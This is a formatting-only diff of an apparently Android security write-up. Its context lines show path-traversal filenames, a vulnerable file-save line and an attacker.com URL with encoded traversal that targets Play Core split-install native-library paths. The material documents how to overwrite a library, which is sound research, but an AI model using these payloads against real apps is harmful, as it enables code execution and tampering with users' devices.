@@ -45,7 +45,7 @@ Two patterns:
 
 **Malicious filenames:**
 
-```
+```text
 ../../../PathTraversal/code.txt
 ../../../../data/local/tmp/payload.sh
 ../../../Android/data/com.target.app/files/config.xml
@@ -101,7 +101,7 @@ File savePath = new File(downloadsDir, filename); // traversal occurs here
 
 Deeper traversal → app private data:
 
-```
+```text
 https://attacker.com/x/x/x/x/x/..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2F<package>%2Ffiles%2Fsplitcompat%2F<id>%2Fnative-libraries%2F<ModuleName>.config.arm64_v8a%2Flibopencv_info.so
 ```
 
@@ -109,7 +109,7 @@ https://attacker.com/x/x/x/x/x/..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2F<package>%
 
 Apps using Play Core load native libs from:
 
-```
+```text
 /data/data/<package>/files/splitcompat/<id>/native-libraries/<FeatureModule>.config.arm64_v8a/
 ```
 
